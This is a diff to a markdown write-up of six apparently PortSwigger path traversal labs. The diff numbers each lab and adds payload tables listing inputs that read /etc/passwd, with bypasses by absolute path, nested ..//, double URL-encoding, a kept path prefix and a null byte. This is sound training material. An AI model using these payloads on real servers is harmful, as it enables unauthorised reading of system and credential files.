@@ -19,7 +19,7 @@ Path traversal (also called directory traversal) is a vulnerability that occurs 
 ---
 
 <details>
-<summary>File path traversal, simple case</summary>
+<summary>1. File path traversal, simple case</summary>
 
 **What I did:**
 
@@ -31,22 +31,31 @@ Path traversal (also called directory traversal) is a vulnerability that occurs 
 
 **Why it worked:** the filename is appended to `/var/www/images/` with no validation, so the three `../` sequences step up to the filesystem root and the server reads `/etc/passwd`.
 
+**Payloads:**
+
+| Step | Input | Output |
+|------|-------|--------|
+| 1 | `filename=10.jpg` | Image returned |
+| 2 | `filename=../../../etc/passwd` | `/etc/passwd` leaked |
+
 **Screenshots:**
 
-![Open lab page](images/file-path-traversal-simple-case/open-page.png)
+![Open lab page](images/01-file-path-traversal-simple-case/open-page.png)
 
-![Burp Proxy history shows parameter filename=10.jpg](images/file-path-traversal-simple-case/burp-history-filename-10.jpg.png)
+![Burp Proxy history shows parameter filename=10.jpg](images/01-file-path-traversal-simple-case/burp-history-filename-10.jpg.png)
 
-![Repeater original image response filename=10.jpg](images/file-path-traversal-simple-case/repeater-original-image-10.jpg.png)
+![Repeater original image response filename=10.jpg](images/01-file-path-traversal-simple-case/repeater-original-image-10.jpg.png)
 
-![Repeater filename=../../../etc/passwd leaks /etc/passwd content](images/file-path-traversal-simple-case/repeater-traversal-etc-passwd-leaked.png)
+![Repeater filename=../../../etc/passwd leaks /etc/passwd content](images/01-file-path-traversal-simple-case/repeater-traversal-etc-passwd-leaked.png)
 
-![Congratulations lab solved](images/file-path-traversal-simple-case/congratulations-solved.png)
+![Congratulations lab solved](images/01-file-path-traversal-simple-case/congratulations-solved.png)
 
 </details>
 
+---
+
 <details>
-<summary>File path traversal, traversal sequences blocked with absolute path bypass</summary>
+<summary>2. File path traversal, traversal sequences blocked with absolute path bypass</summary>
 
 **What I did:**
 
@@ -59,24 +68,34 @@ Path traversal (also called directory traversal) is a vulnerability that occurs 
 
 **Why it worked:** traversal sequences are blocked, but the filename is treated as relative to the default working directory, so an absolute path starting at the filesystem root is read directly with no `../` needed.
 
+**Payloads:**
+
+| Step | Input | Output |
+|------|-------|--------|
+| 1 | `filename=1.jpg` | Image returned |
+| 2 | `filename=../../../etc/passwd` | Blocked |
+| 3 | `filename=/etc/passwd` | `/etc/passwd` leaked |
+
 **Screenshots:**
 
-![Open lab page](images/absolute-path-bypass/open-page.png)
+![Open lab page](images/02-absolute-path-bypass/open-page.png)
 
-![Burp Proxy history shows parameter filename=1.jpg](images/absolute-path-bypass/burp-history-filename-1.jpg.png)
+![Burp Proxy history shows parameter filename=1.jpg](images/02-absolute-path-bypass/burp-history-filename-1.jpg.png)
 
-![Repeater original image response filename=1.jpg](images/absolute-path-bypass/repeater-original-image-1.jpg.png)
+![Repeater original image response filename=1.jpg](images/02-absolute-path-bypass/repeater-original-image-1.jpg.png)
 
-![Repeater filename=../../../etc/passwd blocked 400 No such file](images/absolute-path-bypass/repeater-traversal-blocked-no-such-file.png)
+![Repeater filename=../../../etc/passwd blocked 400 No such file](images/02-absolute-path-bypass/repeater-traversal-blocked-no-such-file.png)
 
-![Repeater filename=/etc/passwd absolute path bypass leaks /etc/passwd](images/absolute-path-bypass/repeater-absolute-path-etc-passwd-leaked.png)
+![Repeater filename=/etc/passwd absolute path bypass leaks /etc/passwd](images/02-absolute-path-bypass/repeater-absolute-path-etc-passwd-leaked.png)
 
-![Congratulations lab solved](images/absolute-path-bypass/congratulations-solved.png)
+![Congratulations lab solved](images/02-absolute-path-bypass/congratulations-solved.png)
 
 </details>
 
+---
+
 <details>
-<summary>File path traversal, traversal sequences stripped non-recursively</summary>
+<summary>3. File path traversal, traversal sequences stripped non-recursively</summary>
 
 **What I did:**
 
@@ -88,22 +107,31 @@ Path traversal (also called directory traversal) is a vulnerability that occurs 
 
 **Why it worked:** the application strips `../` only once (non-recursively), so the nested `..//` loses its inner `../` and the remaining characters re-form `../` after sanitization.
 
+**Payloads:**
+
+| Step | Input | Output |
+|------|-------|--------|
+| 1 | `filename=18.jpg` | Image returned |
+| 2 | `filename=..//..//..//etc/passwd` | `/etc/passwd` leaked |
+
 **Screenshots:**
 
-![Open lab page](images/non-recursive-stripping/open-page.png)
+![Open lab page](images/03-non-recursive-stripping/open-page.png)
 
-![Burp Proxy history shows parameter filename=18.jpg](images/non-recursive-stripping/burp-history-filename-18.jpg.png)
+![Burp Proxy history shows parameter filename=18.jpg](images/03-non-recursive-stripping/burp-history-filename-18.jpg.png)
 
-![Repeater original image response filename=18.jpg](images/non-recursive-stripping/repeater-original-image-18.jpg.png)
+![Repeater original image response filename=18.jpg](images/03-non-recursive-stripping/repeater-original-image-18.jpg.png)
 
-![Repeater nested traversal leaks /etc/passwd content](images/non-recursive-stripping/repeater-nested-traversal-etc-passwd-leaked.png)
+![Repeater nested traversal leaks /etc/passwd content](images/03-non-recursive-stripping/repeater-nested-traversal-etc-passwd-leaked.png)
 
-![Congratulations lab solved](images/non-recursive-stripping/congratulations-solved.png)
+![Congratulations lab solved](images/03-non-recursive-stripping/congratulations-solved.png)
 
 </details>
 
+---
+
 <details>
-<summary>File path traversal, traversal sequences stripped with superfluous URL-decode</summary>
+<summary>4. File path traversal, traversal sequences stripped with superfluous URL-decode</summary>
 
 **What I did:**
 
@@ -117,28 +145,37 @@ Path traversal (also called directory traversal) is a vulnerability that occurs 
 
 **Why it worked:** the block check runs before a superfluous URL-decode, so single-encoded traversal is still seen and blocked, but double-encoded `%252f` passes the check and only becomes `/` during the later decode.
 
+**Payloads:**
+
+| Step | Input | Output |
+|------|-------|--------|
+| 1 | `filename=../../../etc/passwd` | Blocked |
+| 2 | `filename=..%25%32%66..%25%32%66..%25%32%66etc/passwd` | `/etc/passwd` leaked |
+
 **Screenshots:**
 
-![Open lab page](images/superfluous-url-decode/open-page.png)
+![Open lab page](images/04-superfluous-url-decode/open-page.png)
 
-![Burp Proxy history shows parameter filename=1.jpg](images/superfluous-url-decode/burp-history-filename-1.jpg.png)
+![Burp Proxy history shows parameter filename=1.jpg](images/04-superfluous-url-decode/burp-history-filename-1.jpg.png)
 
-![Repeater original image response filename=1.jpg](images/superfluous-url-decode/repeater-original-image-1.jpg.png)
+![Repeater original image response filename=1.jpg](images/04-superfluous-url-decode/repeater-original-image-1.jpg.png)
 
-![Burp Decoder URL-encode slash as %2f](images/superfluous-url-decode/burp-decoder-slash-%2f.png)
+![Burp Decoder URL-encode slash as %2f](images/04-superfluous-url-decode/burp-decoder-slash-%2f.png)
 
-![Repeater single encoded ..%2f..%2f..%2fetc/passwd blocked 400 No such file](images/superfluous-url-decode/repeater-single-encoded-blocked-no-such-file.png)
+![Repeater single encoded ..%2f..%2f..%2fetc/passwd blocked 400 No such file](images/04-superfluous-url-decode/repeater-single-encoded-blocked-no-such-file.png)
 
-![Burp Decoder double URL-encode slash as %25%32%66](images/superfluous-url-decode/burp-decoder-double-encoded-%25%32%66.png)
+![Burp Decoder double URL-encode slash as %25%32%66](images/04-superfluous-url-decode/burp-decoder-double-encoded-%25%32%66.png)
 
-![Repeater double encoded traversal leaks /etc/passwd](images/superfluous-url-decode/repeater-double-encoded-etc-passwd-leaked.png)
+![Repeater double encoded traversal leaks /etc/passwd](images/04-superfluous-url-decode/repeater-double-encoded-etc-passwd-leaked.png)
 
-![Congratulations lab solved](images/superfluous-url-decode/congratulations-solved.png)
+![Congratulations lab solved](images/04-superfluous-url-decode/congratulations-solved.png)
 
 </details>
 
+---
+
 <details>
-<summary>File path traversal, validation of start of path</summary>
+<summary>5. File path traversal, validation of start of path</summary>
 
 **What I did:**
 
@@ -150,22 +187,31 @@ Path traversal (also called directory traversal) is a vulnerability that occurs 
 
 **Why it worked:** validation only checks that the path starts with the expected folder `/var/www/images`, so keeping that prefix and appending `../../../etc/passwd` passes the check and still traverses to the root.
 
+**Payloads:**
+
+| Step | Input | Output |
+|------|-------|--------|
+| 1 | `filename=/var/www/images/1.jpg` | Image returned |
+| 2 | `filename=/var/www/images/../../../etc/passwd` | `/etc/passwd` leaked |
+
 **Screenshots:**
 
-![Open lab page](images/start-of-path-validation/open-page.png)
+![Open lab page](images/05-start-of-path-validation/open-page.png)
 
-![Burp Proxy history shows parameter filename=/var/www/images/1.jpg](images/start-of-path-validation/burp-history-filename-var-www-images-1.jpg.png)
+![Burp Proxy history shows parameter filename=/var/www/images/1.jpg](images/05-start-of-path-validation/burp-history-filename-var-www-images-1.jpg.png)
 
-![Repeater original image response /var/www/images/1.jpg](images/start-of-path-validation/repeater-original-image-var-www-images-1.jpg.png)
+![Repeater original image response /var/www/images/1.jpg](images/05-start-of-path-validation/repeater-original-image-var-www-images-1.jpg.png)
 
-![Repeater /var/www/images/../../../etc/passwd leaks /etc/passwd content](images/start-of-path-validation/repeater-var-www-images-traversal-etc-passwd-leaked.png)
+![Repeater /var/www/images/../../../etc/passwd leaks /etc/passwd content](images/05-start-of-path-validation/repeater-var-www-images-traversal-etc-passwd-leaked.png)
 
-![Congratulations lab solved](images/start-of-path-validation/congratulations-solved.png)
+![Congratulations lab solved](images/05-start-of-path-validation/congratulations-solved.png)
 
 </details>
 
+---
+
 <details>
-<summary>File path traversal, validation of file extension with null byte bypass</summary>
+<summary>6. File path traversal, validation of file extension with null byte bypass</summary>
 
 **What I did:**
 
@@ -177,16 +223,23 @@ Path traversal (also called directory traversal) is a vulnerability that occurs 
 
 **Why it worked:** the filename must end with the expected extension, but the null byte `%00` terminates the path string early, so the server reads `../../../etc/passwd` while the trailing `.png` satisfies the extension check.
 
+**Payloads:**
+
+| Step | Input | Output |
+|------|-------|--------|
+| 1 | `filename=2.jpg` | Image returned |
+| 2 | `filename=../../../etc/passwd%00.png` | `/etc/passwd` leaked |
+
 **Screenshots:**
 
-![Open lab page](images/null-byte-bypass/open-page.png)
+![Open lab page](images/06-null-byte-bypass/open-page.png)
 
-![Burp Proxy history shows parameter filename=2.jpg](images/null-byte-bypass/burp-history-filename-2.jpg.png)
+![Burp Proxy history shows parameter filename=2.jpg](images/06-null-byte-bypass/burp-history-filename-2.jpg.png)
 
-![Repeater original image response filename=2.jpg](images/null-byte-bypass/repeater-original-image-2.jpg.png)
+![Repeater original image response filename=2.jpg](images/06-null-byte-bypass/repeater-original-image-2.jpg.png)
 
-![Repeater filename=../../../etc/passwd%00.png leaks /etc/passwd content](images/null-byte-bypass/repeater-null-byte-etc-passwd-leaked.png)
+![Repeater filename=../../../etc/passwd%00.png leaks /etc/passwd content](images/06-null-byte-bypass/repeater-null-byte-etc-passwd-leaked.png)
 
-![Congratulations lab solved](images/null-byte-bypass/congratulations-solved.png)
+![Congratulations lab solved](images/06-null-byte-bypass/congratulations-solved.png)
 
 </details>
